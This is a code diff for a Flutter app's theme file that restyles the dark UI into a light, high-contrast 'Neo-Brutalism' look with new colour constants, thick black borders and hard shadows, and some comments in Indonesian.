@@ -994,26 +994,30 @@ class HoxtenSocketService extends ChangeNotifier {
 
 
 class HoxtenColors {
-  static const bg = Color(0xFF04070E);
-  static const card = Color(0xFF070F1C);
-  static const cardElevated = Color(0xFF0C1528);
-  static const accent = Color(0xFF8F949B);
-  static const accent2 = Color(0xFF7EABFF);
-  static const accent3 = Color(0xFFB8D3FF);
-  static const success = Color(0xFF4FC878);
-  static const error = Color(0xFFE05C5C);
-  static const warning = Color(0xFFFFA726);
-  static const text = Color(0xFFF8FAFC);
-  static const textMuted = Color(0xFF4A6A9A);
-  static const border = Color(0x1A4F8DFF);
+  // Background & surface (Neo-Brutalism cream/putih)
+  static const bg = Color(0xFFF4F4F0);
+  static const card = Color(0xFFFFFFFF);
+  static const cardElevated = Color(0xFFF8F8F4);
 
-  static const dashBg = HoxtenThemeColors.b0;
-  static const dashSurface = HoxtenThemeColors.b2;
-  static const dashAccent = HoxtenThemeColors.blue;
-  static const dashAccent2 = HoxtenThemeColors.blue2;
-  static const dashAccentSoft = HoxtenThemeColors.cyan;
-  static const dashText = HoxtenThemeColors.t0;
-  static const dashTextMuted = HoxtenThemeColors.t2;
+  // Warna nendang
+  static const accent = Color(0xFF2979FF);   // biru
+  static const accent2 = Color(0xFFFFD600);  // kuning
+  static const accent3 = Color(0xFF7C4DFF);  // ungu
+  static const success = Color(0xFF00E676);  // hijau
+  static const error = Color(0xFFFF1744);    // merah
+  static const warning = Color(0xFFFF9100);  // orange
+  static const text = Color(0xFF000000);
+  static const textMuted = Color(0xFF444444);
+  static const border = Color(0xFF000000);
+
+  // Alias untuk dash* (dipakai widget lain)
+  static const dashBg = Color(0xFFF4F4F0);
+  static const dashSurface = Color(0xFFFFFFFF);
+  static const dashAccent = Color(0xFF2979FF);
+  static const dashAccent2 = Color(0xFFFFD600);
+  static const dashAccentSoft = Color(0xFF00E5FF);
+  static const dashText = Color(0xFF000000);
+  static const dashTextMuted = Color(0xFF444444);
 }
 
 class HoxtenRadius {
@@ -1035,16 +1039,16 @@ class HoxtenAppTheme {
   static ThemeData HoxtenDark() {
     final base = ThemeData(
       useMaterial3: true,
-      brightness: Brightness.dark,
+      brightness: Brightness.light,
       scaffoldBackgroundColor: HoxtenThemeColors.b0,
-      colorScheme: const ColorScheme.dark(
+      colorScheme: const ColorScheme.light(
         primary: HoxtenThemeColors.blue,
         secondary: HoxtenThemeColors.cyan,
         surface: HoxtenThemeColors.b2,
         error: HoxtenThemeColors.red,
         onSurface: HoxtenThemeColors.t0,
       ),
-      splashFactory: InkSparkle.splashFactory,
+      splashFactory: NoSplash.splashFactory,
     );
 
     final textTheme = HoxtenThemeTypography.textTheme(base.textTheme).apply(
@@ -1055,140 +1059,119 @@ class HoxtenAppTheme {
     return base.copyWith(
       textTheme: textTheme,
       appBarTheme: AppBarTheme(
-        backgroundColor: HoxtenThemeColors.b1.withValues(alpha: 0.92),
+        backgroundColor: HoxtenThemeColors.b1,
         elevation: 0,
         scrolledUnderElevation: 0,
         centerTitle: true,
         foregroundColor: HoxtenThemeColors.t0,
-        titleTextStyle: HoxtenThemeTypography.logo(fontSize: 15, letterSpacing: 3.5),
-        iconTheme: const IconThemeData(color: HoxtenThemeColors.t1, size: 20),
+        shape: const Border(
+          bottom: BorderSide(color: Color(0xFF000000), width: 4),
+        ),
+        titleTextStyle: HoxtenThemeTypography.logo(
+          fontSize: 15,
+          letterSpacing: 3.5,
+          color: HoxtenThemeColors.t0,
+        ),
+        iconTheme: const IconThemeData(color: Color(0xFF000000), size: 20),
       ),
       inputDecorationTheme: InputDecorationTheme(
         filled: true,
-        fillColor: HoxtenThemeColors.b2,
-        hintStyle: HoxtenThemeTypography.fieldHint(),
-        labelStyle: HoxtenThemeTypography.tag(fontSize: 9, color: HoxtenThemeColors.t2),
-        contentPadding: const EdgeInsets.symmetric(horizontal: 16, vertical: 14),
+        fillColor: HoxtenThemeColors.b1,
+        hintStyle: HoxtenThemeTypography.fieldHint(
+          color: const Color(0xFF888888),
+        ),
+        labelStyle: HoxtenThemeTypography.tag(
+          fontSize: 9,
+          color: const Color(0xFF444444),
+        ),
+        contentPadding:
+            const EdgeInsets.symmetric(horizontal: 16, vertical: 14),
         border: OutlineInputBorder(
-          borderRadius: BorderRadius.circular(12),
-          borderSide: BorderSide(color: HoxtenThemeColors.blue.withValues(alpha: 0.15)),
+          borderRadius: BorderRadius.circular(6),
+          borderSide: const BorderSide(color: Color(0xFF000000), width: 3),
         ),
         enabledBorder: OutlineInputBorder(
-          borderRadius: BorderRadius.circular(12),
-          borderSide: BorderSide(color: HoxtenThemeColors.blue.withValues(alpha: 0.15)),
+          borderRadius: BorderRadius.circular(6),
+          borderSide: const BorderSide(color: Color(0xFF000000), width: 3),
         ),
         focusedBorder: OutlineInputBorder(
-          borderRadius: BorderRadius.circular(12),
-          borderSide: BorderSide(color: HoxtenThemeColors.cyan.withValues(alpha: 0.55), width: 1.2),
+          borderRadius: BorderRadius.circular(6),
+          borderSide: const BorderSide(color: Color(0xFF2979FF), width: 3),
         ),
       ),
       filledButtonTheme: FilledButtonThemeData(
         style: FilledButton.styleFrom(
           elevation: 0,
+          backgroundColor: HoxtenThemeColors.blue,
+          foregroundColor: Colors.white,
           textStyle: HoxtenThemeTypography.button(),
           padding: const EdgeInsets.symmetric(horizontal: 20, vertical: 14),
-          shape: RoundedRectangleBorder(borderRadius: BorderRadius.circular(12)),
+          shape: RoundedRectangleBorder(
+            borderRadius: BorderRadius.circular(6),
+            side: const BorderSide(color: Color(0xFF000000), width: 3),
+          ),
         ),
       ),
       textButtonTheme: TextButtonThemeData(
-        style: TextButton.styleFrom(textStyle: HoxtenThemeTypography.bodySmall(color: HoxtenThemeColors.t2)),
+        style: TextButton.styleFrom(
+          foregroundColor: HoxtenThemeColors.t0,
+          textStyle: HoxtenThemeTypography.bodySmall(
+            color: const Color(0xFF000000),
+          ),
+        ),
       ),
       dialogTheme: DialogThemeData(
-        backgroundColor: HoxtenThemeColors.b2,
-        titleTextStyle: HoxtenThemeTypography.title(),
-        contentTextStyle: HoxtenThemeTypography.body(),
-        shape: RoundedRectangleBorder(borderRadius: BorderRadius.circular(16)),
+        backgroundColor: HoxtenThemeColors.b1,
+        titleTextStyle: HoxtenThemeTypography.title(
+          color: const Color(0xFF000000),
+        ),
+        contentTextStyle: HoxtenThemeTypography.body(
+          color: const Color(0xFF000000),
+        ),
+        shape: RoundedRectangleBorder(
+          borderRadius: BorderRadius.circular(8),
+          side: const BorderSide(color: Color(0xFF000000), width: 4),
+        ),
       ),
       navigationBarTheme: NavigationBarThemeData(
         height: HoxtenThemeColors.navHeight,
         elevation: 0,
-        backgroundColor: HoxtenThemeColors.b1.withValues(alpha: 0.95),
-        indicatorColor: HoxtenThemeColors.blue.withValues(alpha: 0.18),
+        backgroundColor: HoxtenThemeColors.b1,
+        indicatorColor: const Color(0xFFFFD600),
         labelTextStyle: WidgetStateProperty.resolveWith((states) {
           final selected = states.contains(WidgetState.selected);
-          return HoxtenThemeTypography.navLabel(active: selected);
+          return HoxtenThemeTypography.navLabel(
+            active: selected,
+            color: const Color(0xFF000000),
+          );
         }),
         iconTheme: WidgetStateProperty.resolveWith((states) {
           final selected = states.contains(WidgetState.selected);
           return IconThemeData(
-            color: selected ? HoxtenThemeColors.cyan : HoxtenThemeColors.t2,
+            color: selected
+                ? const Color(0xFF000000)
+                : const Color(0xFF888888),
             size: 18,
           );
         }),
       ),
       snackBarTheme: SnackBarThemeData(
         behavior: SnackBarBehavior.floating,
-        backgroundColor: const Color(0xFF050912),
-        contentTextStyle: HoxtenThemeTypography.bodySmall(color: HoxtenThemeColors.t0),
-      ),
-    );
-  }
-
-  static ThemeData dark() {
-    final base = ThemeData(
-      useMaterial3: true,
-      brightness: Brightness.dark,
-      fontFamily: HoxtenTypography.fontFamily,
-      scaffoldBackgroundColor: HoxtenColors.bg,
-      colorScheme: const ColorScheme.dark(
-        primary: HoxtenColors.accent,
-        secondary: HoxtenColors.accent2,
-        surface: HoxtenColors.card,
-        error: HoxtenColors.error,
-      ),
-      splashFactory: InkSparkle.splashFactory,
-    );
-
-    final textTheme = HoxtenTypography.apply(base.textTheme).apply(
-      bodyColor: HoxtenColors.text,
-      displayColor: HoxtenColors.text,
-    );
-
-    return base.copyWith(
-      textTheme: textTheme,
-      pageTransitionsTheme: const PageTransitionsTheme(
-        builders: {
-          TargetPlatform.android: CupertinoPageTransitionsBuilder(),
-          TargetPlatform.iOS: CupertinoPageTransitionsBuilder(),
-        },
-      ),
-      appBarTheme: AppBarTheme(
-        backgroundColor: Colors.transparent,
-        elevation: 0,
-        scrolledUnderElevation: 0,
-        centerTitle: true,
-        foregroundColor: HoxtenColors.text,
-        titleTextStyle: textTheme.titleMedium?.copyWith(fontWeight: FontWeight.w700, letterSpacing: 0.5),
-      ),
-      inputDecorationTheme: InputDecorationTheme(
-        filled: true,
-        fillColor: HoxtenColors.accent.withValues(alpha: 0.05),
-        hintStyle: TextStyle(fontFamily: HoxtenTypography.fontFamily, color: HoxtenColors.textMuted.withValues(alpha: 0.55), fontSize: 14),
-        labelStyle: TextStyle(fontFamily: HoxtenTypography.fontFamily, color: HoxtenColors.textMuted.withValues(alpha: 0.8), fontSize: 13),
-        contentPadding: const EdgeInsets.symmetric(horizontal: 18, vertical: 16),
-        border: OutlineInputBorder(borderRadius: BorderRadius.circular(HoxtenRadius.sm), borderSide: BorderSide(color: HoxtenColors.accent.withValues(alpha: 0.12))),
-        enabledBorder: OutlineInputBorder(borderRadius: BorderRadius.circular(HoxtenRadius.sm), borderSide: BorderSide(color: HoxtenColors.accent.withValues(alpha: 0.12))),
-        focusedBorder: OutlineInputBorder(borderRadius: BorderRadius.circular(HoxtenRadius.sm), borderSide: const BorderSide(color: HoxtenColors.accent, width: 1.4)),
-      ),
-      snackBarTheme: SnackBarThemeData(
-        behavior: SnackBarBehavior.floating,
-        elevation: 8,
-        shape: RoundedRectangleBorder(borderRadius: BorderRadius.circular(HoxtenRadius.md)),
-        backgroundColor: HoxtenColors.cardElevated,
-      ),
-      filledButtonTheme: FilledButtonThemeData(
-        style: FilledButton.styleFrom(
-          elevation: 0,
-          padding: const EdgeInsets.symmetric(horizontal: 20, vertical: 14),
-          shape: RoundedRectangleBorder(borderRadius: BorderRadius.circular(HoxtenRadius.sm)),
+        backgroundColor: const Color(0xFFFFD600),
+        contentTextStyle: HoxtenThemeTypography.bodySmall(
+          color: const Color(0xFF000000),
+        ),
+        shape: RoundedRectangleBorder(
+          borderRadius: BorderRadius.circular(6),
+          side: const BorderSide(color: Color(0xFF000000), width: 3),
         ),
       ),
     );
   }
 
+  static ThemeData dark() => HoxtenDark();
   static ThemeData light() => HoxtenDark();
 }
-
 abstract final class HoxtenTypography {
   static const fontFamily = HoxtenThemeTypography.fontFamily;
 
@@ -1348,39 +1331,46 @@ abstract final class HoxtenTypography {
 }
 
 abstract final class HoxtenThemeColors {
-  static const accent = Color(0xFF8F949B);
-  static const accent2 = Color(0xFF7EABFF);
-  static const accent3 = Color(0xFFB8D3FF);
-  static const text = Color(0xFFF8FAFC);
-  static const textMuted = Color(0xFF4A6A9A);
-  static const textDim = Color(0xFF1A2D4A);
-  static const red = Color(0xFFE05C5C);
-  static const green = Color(0xFF4FC878);
+  // Warna utama
+  static const accent = Color(0xFF2979FF);   // biru
+  static const accent2 = Color(0xFFFFD600);  // kuning
+  static const accent3 = Color(0xFF7C4DFF);  // ungu
+  static const text = Color(0xFF000000);
+  static const textMuted = Color(0xFF444444);
+  static const textDim = Color(0xFF888888);
+  static const red = Color(0xFFFF1744);
+  static const green = Color(0xFF00E676);
 
-  static const b0 = Color(0xFF0A0A0A);
-  static const b1 = Color(0xFF050D1F);
-  static const b2 = Color(0xFF081428);
-  static const b3 = Color(0xFF0D1E38);
-  static const blue = Color(0xFF1D6FFF);
-  static const blue2 = Color(0xFF4D8FFF);
-  static const cyan = Color(0xFFC0C0C0);
-  static const cyan2 = Color(0xFF00A8CC);
-  static const dashGreen = Color(0xFF00E5A0);
-  static const dashRed = Color(0xFFFF4D6D);
-  static const dashAmber = Color(0xFFFFC34D);
-  static const dashPurple = Color(0xFFA78BFA);
-  static const t0 = Color(0xFFE8F4FF);
-  static const t1 = Color(0xFF8AB4E0);
-  static const t2 = Color(0xFF3D6080);
-  static const cardPurple = Color(0xFFB08AFF);
+  // Background palette (b0 → paling terang, b3 → paling tegas)
+  static const b0 = Color(0xFFF4F4F0);  // cream (scaffold)
+  static const b1 = Color(0xFFFFFFFF);  // putih (surface)
+  static const b2 = Color(0xFFFFFFFF);  // putih (card)
+  static const b3 = Color(0xFFF8F8F4);  // putih tulang
 
-  static const cardSurfaceTop = Color(0xFF0D1E38);
-  static const cardSurfaceBot = Color(0xFF050D1F);
-  static const cardBorder = Color(0xFF1A2F52);
-  static const cardFooter = Color(0xFF06101E);
+  // Aksen warna-warni
+  static const blue = Color(0xFF2979FF);
+  static const blue2 = Color(0xFF5CB7FF);
+  static const cyan = Color(0xFF00E5FF);
+  static const cyan2 = Color(0xFF00B8D4);
+  static const dashGreen = Color(0xFF00E676);
+  static const dashRed = Color(0xFFFF1744);
+  static const dashAmber = Color(0xFFFF9100);
+  static const dashPurple = Color(0xFF7C4DFF);
+
+  // Teks
+  static const t0 = Color(0xFF000000);   // hitam pekat (judul)
+  static const t1 = Color(0xFF444444);   // abu tua (body)
+  static const t2 = Color(0xFF888888);   // abu muda (hint)
+  static const cardPurple = Color(0xFF7C4DFF);
+
+  // Card variants
+  static const cardSurfaceTop = Color(0xFFFFFFFF);
+  static const cardSurfaceBot = Color(0xFFF8F8F4);
+  static const cardBorder = Color(0xFF000000);
+  static const cardFooter = Color(0xFFF4F4F0);
 
   static const navHeight = 70.0;
-  static const radius = 16.0;
+  static const radius = 6.0;   // tegas (bukan 16)
 }
 
 abstract final class HoxtenThemeTypography {
@@ -1580,14 +1570,17 @@ class _HoxtenToast extends StatefulWidget {
   State<_HoxtenToast> createState() => _HoxtenToastState();
 }
 
-class _HoxtenToastState extends State<_HoxtenToast> with SingleTickerProviderStateMixin {
+class _HoxtenToastState extends State<_HoxtenToast>
+    with SingleTickerProviderStateMixin {
   late final AnimationController _ctrl;
   Timer? _timer;
 
   @override
   void initState() {
     super.initState();
-    _ctrl = AnimationController(vsync: this, duration: const Duration(milliseconds: 350))..forward();
+    _ctrl = AnimationController(
+        vsync: this, duration: const Duration(milliseconds: 350))
+      ..forward();
     _timer = Timer(const Duration(seconds: 3), () async {
       await _ctrl.reverse();
       widget.onDismiss();
@@ -1603,7 +1596,9 @@ class _HoxtenToastState extends State<_HoxtenToast> with SingleTickerProviderSta
 
   @override
   Widget build(BuildContext context) {
-    final accent = widget.success ? HoxtenThemeColors.green : HoxtenThemeColors.red;
+    final accent = widget.success
+        ? const Color(0xFF00E676)
+        : const Color(0xFFFF1744);
     return Positioned(
       top: 24,
       left: 20,
@@ -1612,25 +1607,21 @@ class _HoxtenToastState extends State<_HoxtenToast> with SingleTickerProviderSta
         child: FadeTransition(
           opacity: _ctrl,
           child: SlideTransition(
-            position: Tween<Offset>(begin: const Offset(0, -0.08), end: Offset.zero).animate(
-              CurvedAnimation(parent: _ctrl, curve: Curves.easeOutCubic),
-            ),
+            position: Tween<Offset>(
+                    begin: const Offset(0, -0.08), end: Offset.zero)
+                .animate(CurvedAnimation(
+                    parent: _ctrl, curve: Curves.easeOutCubic)),
             child: Material(
               color: Colors.transparent,
               child: Container(
                 padding: const EdgeInsets.fromLTRB(16, 13, 16, 13),
                 decoration: BoxDecoration(
-                  color: const Color(0xF2050912),
-                  borderRadius: BorderRadius.circular(14),
-                  border: Border(
-                    left: BorderSide(color: accent, width: 3),
-                    top: BorderSide(color: accent.withValues(alpha: 0.2)),
-                    right: BorderSide(color: accent.withValues(alpha: 0.2)),
-                    bottom: BorderSide(color: accent.withValues(alpha: 0.2)),
-                  ),
+                  color: HoxtenThemeColors.b1,
+                  borderRadius: BorderRadius.circular(6),
+                  border:
+                      Border.all(color: const Color(0xFF000000), width: 4),
                   boxShadow: [
-                    BoxShadow(color: Colors.black.withValues(alpha: 0.65), blurRadius: 48, offset: const Offset(0, 16)),
-                    BoxShadow(color: accent.withValues(alpha: 0.06), blurRadius: 32),
+                    BoxShadow(color: accent, offset: const Offset(6, 6)),
                   ],
                 ),
                 child: Row(
@@ -1640,14 +1631,17 @@ class _HoxtenToastState extends State<_HoxtenToast> with SingleTickerProviderSta
                       width: 28,
                       height: 28,
                       decoration: BoxDecoration(
-                        color: accent.withValues(alpha: 0.1),
-                        borderRadius: BorderRadius.circular(8),
-                        border: Border.all(color: accent.withValues(alpha: 0.18)),
+                        color: accent,
+                        borderRadius: BorderRadius.circular(4),
+                        border: Border.all(
+                            color: const Color(0xFF000000), width: 2),
                       ),
                       child: Icon(
-                        widget.success ? Icons.check_circle_outline : Icons.error_outline,
-                        size: 13,
-                        color: accent,
+                        widget.success
+                            ? Icons.check_circle_outline
+                            : Icons.error_outline,
+                        size: 16,
+                        color: const Color(0xFF000000),
                       ),
                     ),
                     const SizedBox(width: 12),
@@ -1659,14 +1653,14 @@ class _HoxtenToastState extends State<_HoxtenToast> with SingleTickerProviderSta
                             widget.title,
                             style: HoxtenThemeTypography.tag(
                               fontSize: 11,
-                              color: widget.success ? const Color(0xFF6EE09A) : const Color(0xFFF08080),
+                              color: const Color(0xFF000000),
                             ),
                           ),
                           const SizedBox(height: 3),
                           Text(
                             widget.message,
                             style: HoxtenThemeTypography.bodySmall(
-                              color: widget.success ? const Color(0xB396DCAA) : const Color(0xB3DCAAAA),
+                              color: const Color(0xFF444444),
                             ),
                           ),
                         ],
@@ -1703,22 +1697,23 @@ class HoxtenCard extends StatelessWidget {
   Widget build(BuildContext context) {
     final card = Container(
       decoration: BoxDecoration(
-        borderRadius: BorderRadius.circular(16),
-        color: HoxtenThemeColors.b2,
+        borderRadius: BorderRadius.circular(8),
+        color: HoxtenThemeColors.b1,
         border: Border.all(
-          color: selected ? HoxtenThemeColors.cyan.withValues(alpha: 0.45) : HoxtenThemeColors.blue.withValues(alpha: 0.14),
-          width: selected ? 1.2 : 1,
+          color: selected ? const Color(0xFF2979FF) : const Color(0xFF000000),
+          width: selected ? 4 : 3,
         ),
         boxShadow: [
           BoxShadow(
-            color: HoxtenThemeColors.blue.withValues(alpha: 0.06),
-            blurRadius: 20,
-            offset: const Offset(0, 8),
+            color:
+                selected ? const Color(0xFF2979FF) : const Color(0xFF000000),
+            offset: const Offset(4, 4),
+            blurRadius: 0,
           ),
         ],
       ),
       child: ClipRRect(
-        borderRadius: BorderRadius.circular(16),
+        borderRadius: BorderRadius.circular(6),
         child: Stack(
           children: [
             if (accent)
@@ -1727,19 +1722,21 @@ class HoxtenCard extends StatelessWidget {
                 top: 14,
                 bottom: 14,
                 child: Container(
-                  width: 3,
+                  width: 5,
                   decoration: BoxDecoration(
                     gradient: const LinearGradient(
                       begin: Alignment.topCenter,
                       end: Alignment.bottomCenter,
-                      colors: [HoxtenThemeColors.cyan, HoxtenThemeColors.blue],
+                      colors: [Color(0xFF00E5FF), Color(0xFF2979FF)],
                     ),
                     borderRadius: BorderRadius.circular(99),
                   ),
                 ),
               ),
             Padding(
-              padding: padding.copyWith(left: accent ? padding.left + 6 : padding.left),
+              padding: padding.copyWith(
+                left: accent ? padding.left + 8 : padding.left,
+              ),
               child: child,
             ),
           ],
@@ -1751,10 +1748,10 @@ class HoxtenCard extends StatelessWidget {
     return Material(
       color: Colors.transparent,
       child: InkWell(
-        borderRadius: BorderRadius.circular(16),
+        borderRadius: BorderRadius.circular(8),
         onTap: onTap,
-        splashColor: HoxtenThemeColors.cyan.withValues(alpha: 0.08),
-        highlightColor: HoxtenThemeColors.blue.withValues(alpha: 0.06),
+        splashColor: const Color(0x332979FF),
+        highlightColor: const Color(0x112979FF),
         child: card,
       ),
     );
@@ -1777,7 +1774,7 @@ class HoxtenSheetChrome extends StatelessWidget {
         width: 40,
         height: 4,
         decoration: BoxDecoration(
-          color: HoxtenThemeColors.cyan.withValues(alpha: 0.35),
+          color: const Color(0xFF000000),
           borderRadius: BorderRadius.circular(99),
         ),
       );
@@ -1787,17 +1784,23 @@ class HoxtenSheetChrome extends StatelessWidget {
     return Container(
       padding: padding,
       decoration: BoxDecoration(
-        color: HoxtenThemeColors.b2,
+        color: HoxtenThemeColors.b1,
         borderRadius: topRadius
-            ? const BorderRadius.vertical(top: Radius.circular(22))
-            : BorderRadius.circular(20),
-        border: Border.all(color: HoxtenThemeColors.blue.withValues(alpha: 0.18)),
+            ? const BorderRadius.vertical(top: Radius.circular(12))
+            : BorderRadius.circular(10),
+        border: Border.all(color: const Color(0xFF000000), width: 4),
+        boxShadow: const [
+          BoxShadow(
+            color: Color(0xFF000000),
+            offset: Offset(-4, -4),
+            blurRadius: 0,
+          ),
+        ],
       ),
       child: child,
     );
   }
 }
-
 class HoxtenSectionLabel extends StatelessWidget {
   const HoxtenSectionLabel(this.text, {super.key});
 
@@ -1893,7 +1896,12 @@ class SyncCard extends StatelessWidget {
 }
 
 class DashCard extends StatelessWidget {
-  const DashCard({super.key, required this.child, this.padding = const EdgeInsets.all(18), this.onTap});
+  const DashCard({
+    super.key,
+    required this.child,
+    this.padding = const EdgeInsets.all(18),
+    this.onTap,
+  });
 
   final Widget child;
   final EdgeInsets padding;
@@ -1904,16 +1912,15 @@ class DashCard extends StatelessWidget {
     final card = Container(
       padding: padding,
       decoration: BoxDecoration(
-        borderRadius: BorderRadius.circular(HoxtenRadius.md),
-        gradient: LinearGradient(
-          begin: Alignment.topLeft,
-          end: Alignment.bottomRight,
-          colors: [HoxtenThemeColors.b3.withValues(alpha: 0.9), HoxtenThemeColors.b2],
-        ),
-        border: Border.all(color: HoxtenThemeColors.blue.withValues(alpha: 0.14)),
-        boxShadow: [
-          BoxShadow(color: HoxtenColors.dashAccent.withValues(alpha: 0.08), blurRadius: 20, offset: const Offset(0, 8)),
-          BoxShadow(color: Colors.black.withValues(alpha: 0.03), blurRadius: 8, offset: const Offset(0, 2)),
+        borderRadius: BorderRadius.circular(8),
+        color: HoxtenThemeColors.b1,
+        border: Border.all(color: const Color(0xFF000000), width: 3),
+        boxShadow: const [
+          BoxShadow(
+            color: Color(0xFF000000),
+            offset: Offset(4, 4),
+            blurRadius: 0,
+          ),
         ],
       ),
       child: child,
@@ -1923,10 +1930,9 @@ class DashCard extends StatelessWidget {
     return Material(
       color: Colors.transparent,
       child: InkWell(
-        borderRadius: BorderRadius.circular(HoxtenRadius.md),
+        borderRadius: BorderRadius.circular(8),
         onTap: onTap,
-        splashColor: HoxtenColors.dashAccent.withValues(alpha: 0.08),
-        highlightColor: HoxtenColors.dashAccent.withValues(alpha: 0.04),
+        splashColor: const Color(0x112979FF),
         child: card,
       ),
     );
@@ -1934,32 +1940,38 @@ class DashCard extends StatelessWidget {
 }
 
 class ElegantCard extends StatelessWidget {
-  const ElegantCard({super.key, required this.child, this.padding = const EdgeInsets.all(18), this.accent = false, this.onTap});
+  const ElegantCard({
+    super.key,
+    required this.child,
+    this.padding = const EdgeInsets.all(18),
+    this.accent = false,
+    this.onTap,
+  });
 
   final Widget child;
   final EdgeInsets padding;
   final bool accent;
   final VoidCallback? onTap;
 
-  static const surface = HoxtenThemeColors.b2;
+  static const surface = HoxtenThemeColors.b1;
 
   @override
   Widget build(BuildContext context) {
     final card = Container(
       decoration: BoxDecoration(
-        borderRadius: BorderRadius.circular(20),
+        borderRadius: BorderRadius.circular(8),
         color: surface,
-        border: Border.all(color: HoxtenColors.dashAccent.withValues(alpha: 0.11)),
-        boxShadow: [
+        border: Border.all(color: const Color(0xFF000000), width: 3),
+        boxShadow: const [
           BoxShadow(
-            color: HoxtenColors.dashAccent.withValues(alpha: 0.05),
-            blurRadius: 14,
-            offset: const Offset(0, 5),
+            color: Color(0xFF000000),
+            offset: Offset(4, 4),
+            blurRadius: 0,
           ),
         ],
       ),
       child: ClipRRect(
-        borderRadius: BorderRadius.circular(20),
+        borderRadius: BorderRadius.circular(6),
         child: Stack(
           children: [
             if (accent)
@@ -1968,15 +1980,14 @@ class ElegantCard extends StatelessWidget {
                 top: 14,
                 bottom: 14,
                 child: Container(
-                  width: 3,
-                  decoration: BoxDecoration(
-                    color: HoxtenColors.dashAccent.withValues(alpha: 0.75),
-                    borderRadius: BorderRadius.circular(99),
-                  ),
+                  width: 4,
+                  color: const Color(0xFF2979FF),
                 ),
               ),
             Padding(
-              padding: padding.copyWith(left: accent ? padding.left + 6 : padding.left),
+              padding: padding.copyWith(
+                left: accent ? padding.left + 8 : padding.left,
+              ),
               child: child,
             ),
           ],
@@ -1988,9 +1999,9 @@ class ElegantCard extends StatelessWidget {
     return Material(
       color: Colors.transparent,
       child: InkWell(
+        borderRadius: BorderRadius.circular(8),
         onTap: onTap,
-        borderRadius: BorderRadius.circular(20),
-        splashColor: HoxtenColors.dashAccent.withValues(alpha: 0.06),
+        splashColor: const Color(0x112979FF),
         child: card,
       ),
     );
@@ -2224,7 +2235,12 @@ class SyncStatusChip extends StatelessWidget {
 }
 
 class SyncHeroBanner extends StatelessWidget {
-  const SyncHeroBanner({super.key, required this.title, required this.subtitle, this.light = true});
+  const SyncHeroBanner({
+    super.key,
+    required this.title,
+    required this.subtitle,
+    this.light = true,
+  });
 
   final String title;
   final String subtitle;
@@ -2235,20 +2251,14 @@ class SyncHeroBanner extends StatelessWidget {
     return Container(
       padding: const EdgeInsets.all(22),
       decoration: BoxDecoration(
-        borderRadius: BorderRadius.circular(HoxtenRadius.lg),
-        gradient: LinearGradient(
-          begin: Alignment.topLeft,
-          end: Alignment.bottomRight,
-          colors: light
-              ? [HoxtenColors.dashAccent.withValues(alpha: 0.18), Colors.white.withValues(alpha: 0.95), HoxtenColors.dashAccent2.withValues(alpha: 0.1)]
-              : [HoxtenColors.accent.withValues(alpha: 0.2), HoxtenColors.card, HoxtenColors.accent2.withValues(alpha: 0.08)],
-        ),
-        border: Border.all(color: (light ? HoxtenColors.dashAccent : HoxtenColors.accent).withValues(alpha: 0.2)),
-        boxShadow: [
+        borderRadius: BorderRadius.circular(8),
+        color: HoxtenThemeColors.b1,
+        border: Border.all(color: const Color(0xFF000000), width: 3),
+        boxShadow: const [
           BoxShadow(
-            color: (light ? HoxtenColors.dashAccent : HoxtenColors.accent).withValues(alpha: 0.1),
-            blurRadius: 24,
-            offset: const Offset(0, 10),
+            color: Color(0xFFFFD600),
+            offset: Offset(6, 6),
+            blurRadius: 0,
           ),
         ],
       ),
@@ -2257,20 +2267,20 @@ class SyncHeroBanner extends StatelessWidget {
         children: [
           Text(
             title,
-            style: TextStyle(
+            style: const TextStyle(
               fontSize: 24,
               fontWeight: FontWeight.w900,
               letterSpacing: -0.5,
-              color: light ? const Color(0xFF6B2848) : HoxtenColors.text,
+              color: Color(0xFF000000),
             ),
           ),
           const SizedBox(height: 6),
           Text(
             subtitle,
-            style: TextStyle(
+            style: const TextStyle(
               fontSize: 13,
               height: 1.4,
-              color: light ? HoxtenColors.dashText.withValues(alpha: 0.85) : HoxtenColors.textMuted,
+              color: Color(0xFF444444),
             ),
           ),
         ],
@@ -2287,24 +2297,26 @@ bool _scaffoldHasBottomChrome(BuildContext context) {
       scaffold.widget.floatingActionButton != null;
 }
 
-void showSyncSnack(BuildContext context, String message, {bool error = false, bool success = false}) {
+void showSyncSnack(
+    BuildContext context, String message,
+    {bool error = false, bool success = false}) {
   final icon = error
       ? Icons.error_outline_rounded
       : success
           ? Icons.check_circle_outline_rounded
           : Icons.info_outline_rounded;
   final color = error
-      ? HoxtenThemeColors.dashRed
+      ? const Color(0xFFFF1744)
       : success
-          ? HoxtenThemeColors.dashGreen
-          : HoxtenThemeColors.cyan;
+          ? const Color(0xFF00E676)
+          : const Color(0xFFFFD600);
   final pinned = _scaffoldHasBottomChrome(context);
 
   ScaffoldMessenger.of(context)
     ..hideCurrentSnackBar()
     ..showSnackBar(
       SnackBar(
-        backgroundColor: HoxtenThemeColors.b3,
+        backgroundColor: HoxtenThemeColors.b1,
         content: Row(
           children: [
             Icon(icon, color: color, size: 20),
@@ -2312,13 +2324,19 @@ void showSyncSnack(BuildContext context, String message, {bool error = false, bo
             Expanded(
               child: Text(
                 message,
-                style: HoxtenThemeTypography.bodySmall(color: HoxtenThemeColors.t0).copyWith(fontWeight: FontWeight.w600),
+                style: HoxtenThemeTypography.bodySmall(
+                        color: const Color(0xFF000000))
+                    .copyWith(fontWeight: FontWeight.w700),
               ),
             ),
           ],
         ),
         behavior: pinned ? SnackBarBehavior.fixed : SnackBarBehavior.floating,
         margin: pinned ? null : const EdgeInsets.fromLTRB(16, 12, 16, 16),
+        shape: RoundedRectangleBorder(
+          borderRadius: BorderRadius.circular(6),
+          side: const BorderSide(color: Color(0xFF000000), width: 3),
+        ),
         duration: const Duration(seconds: 3),
       ),
     );
@@ -2331,45 +2349,9 @@ class DarkMeshBackground extends StatelessWidget {
 
   @override
   Widget build(BuildContext context) {
-    return Stack(
-      fit: StackFit.expand,
-      children: [
-        const DecoratedBox(
-          decoration: BoxDecoration(
-            gradient: LinearGradient(
-              begin: Alignment.topCenter,
-              end: Alignment.bottomCenter,
-              colors: [Color(0xFF060B16), HoxtenColors.bg],
-            ),
-          ),
-        ),
-        Positioned(
-          top: -120,
-          right: -80,
-          child: Container(
-            width: 280,
-            height: 280,
-            decoration: BoxDecoration(
-              shape: BoxShape.circle,
-              gradient: RadialGradient(colors: [HoxtenColors.accent.withValues(alpha: 0.18), Colors.transparent]),
-            ),
-          ),
-        ),
-        Positioned(
-          bottom: -60,
-          left: -40,
-          child: Container(
-            width: 220,
-            height: 220,
-            decoration: BoxDecoration(
